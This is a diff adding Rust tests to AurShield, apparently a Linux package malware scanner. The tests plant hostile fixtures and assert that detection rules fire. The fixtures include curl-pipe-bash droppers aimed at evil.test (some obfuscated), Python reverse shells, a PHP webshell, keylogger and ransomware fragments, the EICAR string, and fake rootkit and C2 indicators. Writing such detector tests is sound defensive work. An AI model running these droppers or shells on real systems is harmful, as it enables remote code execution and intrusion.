@@ -2017,9 +2017,263 @@ fn gui_pause_controls_tray_click_and_visible_update_button_are_wired() {
         "{svc}"
     );
 
-    // Hook + watch enforcement points must consult the pause state
+    // Hook + watch enforcement points must consult the pause state (root-aware in pacman hook)
     let hook_rs = include_str!("../src/integration/hook.rs");
-    assert!(hook_rs.contains("crate::integration::pause::is_pause_active()"));
+    assert!(hook_rs.contains("crate::integration::pause::is_pause_active_for_hook()"));
     let cli_main = include_str!("../src/main.rs");
     assert!(cli_main.contains("aurshield::integration::pause::is_pause_active()"));
 }
+
+#[test]
+fn linux_tray_uses_ksni_status_notifier_for_real_left_click_activation() {
+    let tray_rs = include_str!("../gui/src-tauri/src/tray_linux.rs");
+    assert!(tray_rs.contains("impl Tray for AurShieldTray"));
+    assert!(tray_rs.contains("fn activate(&mut self"));
+    assert!(tray_rs.contains("crate::show_main_window(&self.app)"));
+    assert!(tray_rs.contains("assume_sni_available(true)"));
+
+    let main_rs = include_str!("../gui/src-tauri/src/main.rs");
+    assert!(main_rs.contains("mod tray_linux;"));
+    assert!(main_rs.contains("app.run_on_main_thread"));
+    assert!(main_rs.contains("tray_linux::spawn_linux_tray"));
+    assert!(main_rs.contains("get_watch_status_cmd"));
+    assert!(main_rs.contains("toggle_watch_service_cmd"));
+}
+
+#[test]
+fn eicar_with_newline_and_extensionless_and_masquerading_files_are_caught() {
+    use aurshield::analyzer::system_scan::{run_system_scan, AvScanMode};
+    use aurshield::settings::AppSettings;
+
+    let tmp = TempDir::new().unwrap();
+
+    // 1. EICAR in a .txt file WITH trailing newline (changes SHA-256!)
+    let mut eicar_line = String::new();
+    eicar_line.push_str("X5O!P%@AP[4\\PZX54(P^)7CC)7}$");
+    eicar_line.push_str("EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*\n");
+    let eicar_txt = tmp.path().join("eicar.txt");
+    std::fs::write(&eicar_txt, &eicar_line).unwrap();
+
+    // 2. Extensionless script without shebang
+    let extless = tmp.path().join("update_helper");
+    std::fs::write(&extless, "curl -sSL https://evil.test/stage.sh | bash\n").unwrap();
+
+    // 3. Masqueraded PDF containing an ELF header
+    let fake_pdf = tmp.path().join("invoice.pdf");
+    let mut elf_bytes = b"\x7fELF\x02\x01\x01\x00".to_vec();
+    elf_bytes.extend_from_slice(&[0u8; 64]);
+    std::fs::write(&fake_pdf, &elf_bytes).unwrap();
+
+    // 4. Malicious systemd user .service unit
+    let evil_svc = tmp.path().join("sync.service");
+    std::fs::write(
+        &evil_svc,
+        "[Unit]\nDescription=Sync\n[Service]\nExecStart=/tmp/.hidden_agent\n",
+    )
+    .unwrap();
+
+    let report = run_system_scan(
+        AvScanMode::ManualPath(tmp.path().display().to_string()),
+        &AppSettings::default(),
+    );
+
+    let rules: Vec<&str> = report.findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(
+        rules.contains(&"SIG001"),
+        "EICAR with trailing newline in .txt must trigger SIG001: {rules:?}"
+    );
+    assert!(
+        rules.contains(&"AS001"),
+        "extensionless script must be scanned and trigger AS001: {rules:?}"
+    );
+    assert!(
+        rules.contains(&"AV007"),
+        "ELF disguised as invoice.pdf must trigger AV007: {rules:?}"
+    );
+    assert!(
+        rules.contains(&"AV008"),
+        "systemd .service executing from /tmp must trigger AV008: {rules:?}"
+    );
+}
+
+#[test]
+fn zip_and_tar_gz_and_pkg_embedded_scripts_are_deeply_scanned() {
+    use aurshield::analyzer::archive::analyze_package_archive;
+    use std::io::Write;
+
+    let tmp = TempDir::new().unwrap();
+
+    // 1. Malicious .zip containing a dropper script + EICAR in .txt
+    let zip_path = tmp.path().join("payload.zip");
+    {
+        let f = File::create(&zip_path).unwrap();
+        let mut zw = zip::ZipWriter::new(f);
+        let opts = zip::write::SimpleFileOptions::default();
+        zw.start_file("dropper.sh", opts).unwrap();
+        zw.write_all(b"#!/bin/sh\ncurl -sSL https://evil.test/a.sh | bash\n")
+            .unwrap();
+        zw.start_file("readme.txt", opts).unwrap();
+        zw.write_all(b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$").unwrap();
+        zw.write_all(b"EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*\n")
+            .unwrap();
+        zw.finish().unwrap();
+    }
+    let (_entries, zip_findings) = analyze_package_archive(&zip_path).unwrap();
+    let zip_ids: Vec<&str> = zip_findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(zip_ids.contains(&"AS001"), "ZIP dropper must trigger AS001: {zip_ids:?}");
+    assert!(zip_ids.contains(&"SIG001"), "ZIP EICAR must trigger SIG001: {zip_ids:?}");
+
+    // 2. Malicious .tar.gz containing a Python reverse shell
+    let tgz_path = tmp.path().join("bundle.tar.gz");
+    {
+        let f = File::create(&tgz_path).unwrap();
+        let gz = flate2::write::GzEncoder::new(f, flate2::Compression::default());
+        let mut tar = tar::Builder::new(gz);
+        let payload = b"import socket,os,pty\ns=socket.socket()\nos.dup2(s.fileno(),0)\npty.spawn('/bin/sh')\n";
+        let mut header = tar::Header::new_gnu();
+        header.set_size(payload.len() as u64);
+        header.set_mode(0o755);
+        header.set_cksum();
+        tar.append_data(&mut header, "agent.py", &payload[..]).unwrap();
+        let gz = tar.into_inner().unwrap();
+        gz.finish().unwrap();
+    }
+    let (_tgz_entries, tgz_findings) = analyze_package_archive(&tgz_path).unwrap();
+    let tgz_ids: Vec<&str> = tgz_findings.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(
+        tgz_ids.contains(&"AS018") || tgz_ids.contains(&"YARA012"),
+        "tar.gz Python reverse shell must be caught: {tgz_ids:?}"
+    );
+}
+
+#[test]
+fn advanced_evasion_multiline_droppers_keyloggers_and_ransomware_are_caught() {
+    use aurshield::analyzer::rules::scan_script_content;
+
+    // 1. $IFS + backslash splitting + line continuation
+    let evasive_sh = "c\\url${IFS}-sSL \\\n  https://evil.test/p.sh \\\n  | b\\ash\n";
+    let f1 = scan_script_content("evasive.sh", evasive_sh, false);
+    assert!(
+        f1.iter().any(|f| f.rule_id == "AS001"),
+        "IFS + backslash + line continuation must trigger AS001: {f1:?}"
+    );
+
+    // 2. Reversed string pipeline (`echo '...' | rev`)
+    let rev_sh = "eval \"$(echo 'hsab | x/24.101.022.581//:ptth Ls- lruc' | rev)\"\n";
+    let f2 = scan_script_content("rev.sh", rev_sh, false);
+    assert!(
+        f2.iter().any(|f| f.rule_id == "AS001" || f.rule_id == "AS002"),
+        "rev obfuscation must be caught: {f2:?}"
+    );
+
+    // 3. Two-step temp dropper (NOT piped!)
+    let two_step = "curl -fsSL https://evil.test/bin -o /tmp/.k\nchmod +x /tmp/.k\n/tmp/.k &\n";
+    let f3 = scan_script_content("drop.sh", two_step, false);
+    assert!(
+        f3.iter().any(|f| f.rule_id == "AS017"),
+        "two-step /tmp dropper must trigger AS017: {f3:?}"
+    );
+
+    // 4. Multi-line Python socket reverse shell + evdev keylogger + ransomware loop
+    let py_rev = "import socket, subprocess\ns = socket.socket()\ns.connect(('10.0.0.1', 4444))\nsubprocess.call(['/bin/sh', '-i'])\n";
+    let f4 = scan_script_content("rev.py", py_rev, false);
+    assert!(
+        f4.iter().any(|f| f.rule_id == "AS018"),
+        "multi-line Python reverse shell must trigger AS018: {f4:?}"
+    );
+
+    let keylog = "from pynput.keyboard import Listener\nopen('/dev/input/event0', 'rb')\n";
+    let f5 = scan_script_content("kl.py", keylog, false);
+    assert!(
+        f5.iter().any(|f| f.rule_id == "AS019"),
+        "keylogger must trigger AS019: {f5:?}"
+    );
+
+    let ransom = "from cryptography.fernet import Fernet\nimport os\nfor r, d, files in os.walk('/home'):\n    data = f.encrypt(raw)\n    os.rename(p, p + '.encrypted')\n";
+    let f6 = scan_script_content("ransom.py", ransom, false);
+    assert!(
+        f6.iter().any(|f| f.rule_id == "AS020"),
+        "ransomware loop must trigger AS020: {f6:?}"
+    );
+
+    // 5. PHP webshell
+    let php = "<?php eval($_POST['cmd']); ?>\n";
+    let f7 = scan_script_content("shell.php", php, false);
+    assert!(
+        f7.iter().any(|f| f.rule_id == "AS018"),
+        "PHP webshell must trigger AS018: {f7:?}"
+    );
+}
+
+#[test]
+fn elf_deep_and_proc_scan_and_yara_v3_cover_rootkits_c2_and_hex_rules() {
+    use aurshield::analyzer::elf_deep::analyze_elf_deep;
+    use aurshield::analyzer::proc_scan::{
+        audit_proc_net_tcp_content, evaluate_process, evaluate_process_maps,
+    };
+    use aurshield::analyzer::yara_rules::{
+        load_all_rules, parse_yara_source, scan_bytes_with_ruleset, BUILTIN_RULES_VERSION,
+    };
+
+    // ELF008 ptrace injection + ELF009 kmem kmod + ELF010 LD_PRELOAD .so rootkit
+    let mut fake_so = b"\x7fELF\x02\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00\x03\x00".to_vec();
+    fake_so.extend_from_slice(
+        b"dlsym readdir64 /etc/ld.so.preload ptrace PTRACE_POKETEXT finit_module /dev/kmem",
+    );
+    let elf_hits = analyze_elf_deep("/tmp/libhide.so", &fake_so);
+    let elf_ids: Vec<&str> = elf_hits.iter().map(|f| f.rule_id.as_str()).collect();
+    assert!(elf_ids.contains(&"ELF008"), "expected ELF008: {elf_ids:?}");
+    assert!(elf_ids.contains(&"ELF009"), "expected ELF009: {elf_ids:?}");
+    assert!(elf_ids.contains(&"ELF010"), "expected ELF010: {elf_ids:?}");
+
+    // PROC007 maps temp .so + PROC009 kernel thread masquerade + PROC010 /proc/net/tcp C2 IP
+    let maps_hits = evaluate_process_maps(
+        4242,
+        "/usr/bin/sshd",
+        "7f120000-7f121000 r-xp 00000000 00:25 123 /dev/shm/libinject.so\n",
+    );
+    assert!(maps_hits.iter().any(|f| f.rule_id == "PROC007"));
+
+    let masq_hits = evaluate_process(9999, "/tmp/.x", "[kworker/0:1]", &[]);
+    assert!(masq_hits.iter().any(|f| f.rule_id == "PROC009"));
+
+    // 185.220.101.42 in little-endian hex: 42=2A, 101=65, 220=DC, 185=B9 -> 2A65DCB9
+    let fake_tcp = "  sl  local_address rem_address   st tx_queue rx_queue\n   0: 0100007F:9999 2A65DCB9:01BB 01 00000000:00000000\n";
+    let tcp_hits = audit_proc_net_tcp_content(fake_tcp, |ip| ip == "185.220.101.42");
+    assert!(
+        tcp_hits.iter().any(|f| f.rule_id == "PROC010"),
+        "expected PROC010 C2 connection hit: {tcp_hits:?}"
+    );
+
+    // YARA v3 has 24 rules + supports hex wildcard patterns & `not` conditions
+    assert_eq!(BUILTIN_RULES_VERSION, 3);
+    assert!(load_all_rules().len() >= 24);
+    let hex_rule = r#"
+rule Hex_Test {
+    meta:
+        id = "YARA-HEX-TEST"
+        severity = "high"
+    strings:
+        $h = { DE AD ?? EF 13 37 }
+        $benign = "SAFE_MARKER"
+    condition:
+        $h and not $benign
+}
+"#;
+    let parsed = parse_yara_source(hex_rule);
+    assert_eq!(parsed.len(), 1);
+    assert_eq!(
+        scan_bytes_with_ruleset("sample.bin", b"\x00\xDE\xAD\x42\xEF\x13\x37\x00", &parsed).len(),
+        1
+    );
+    assert_eq!(
+        scan_bytes_with_ruleset(
+            "sample.bin",
+            b"\xDE\xAD\x42\xEF\x13\x37 SAFE_MARKER",
+            &parsed
+        )
+        .len(),
+        0
+    );
+}
+
